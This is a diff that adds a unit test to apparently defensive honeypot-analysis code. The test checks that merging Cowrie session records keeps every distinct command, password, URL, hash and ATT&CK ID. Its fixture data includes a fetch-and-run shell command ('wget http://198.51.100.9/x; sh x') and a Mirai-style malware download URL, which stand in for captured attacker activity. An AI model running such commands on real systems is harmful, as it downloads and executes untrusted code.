@@ -66,6 +66,25 @@ class LeanEvidence(unittest.TestCase):
         self.assertNotIn("timeline", json.dumps(recs))
         self.assertEqual(lean["session_tag_meanings"]["make-executable"]["attack"], "T1222.002")
 
+    def test_nothing_the_answer_is_checked_against_is_lost(self):
+        """Every distinct command, password, URL, hash and ATT&CK ID in the full evidence is still there after merging,
+        so the ATT&CK guard and the model see the same facts; only copies and repeats go."""
+        import re
+        sessions = [bot_session(i) for i in range(60)] + [bot_session(99, CMDS + ["wget http://198.51.100.9/x; sh x"])]
+        raw = {"cowrie_session_records": sessions, "captured_sample_static_analysis": [sample()]}
+        before, after = json.dumps(raw), json.dumps(analyst.lean_ip_evidence(raw))
+        facts = set(re.findall(r"T\d{4}(?:\.\d{3})?", before))
+        for s in sessions:
+            facts.update(s["commands"])
+            facts.update(l["p"] for l in s["logins"])
+            facts.update(f["url"] for f in s["files"])
+            facts.update(f["sha256"] for f in s["files"])
+        facts.update(["http://198.51.100.7/bins/sora.arm", "Mirai_Loader", "mirai"])
+        missing = [f for f in facts if json.dumps(f)[1:-1] not in after]
+        self.assertEqual(missing, [])
+        merged = next(r for r in analyst.lean_ip_evidence(raw)["cowrie_session_records"] if r.get("identical_sessions"))
+        self.assertEqual(merged["score_range"], [40, 40])
+
     def test_sample_keeps_verdicts_and_indicators_not_string_dump(self):
         lean = analyst.lean_ip_evidence({"captured_sample_static_analysis": [sample()]})
         rec = lean["captured_sample_static_analysis"][0]
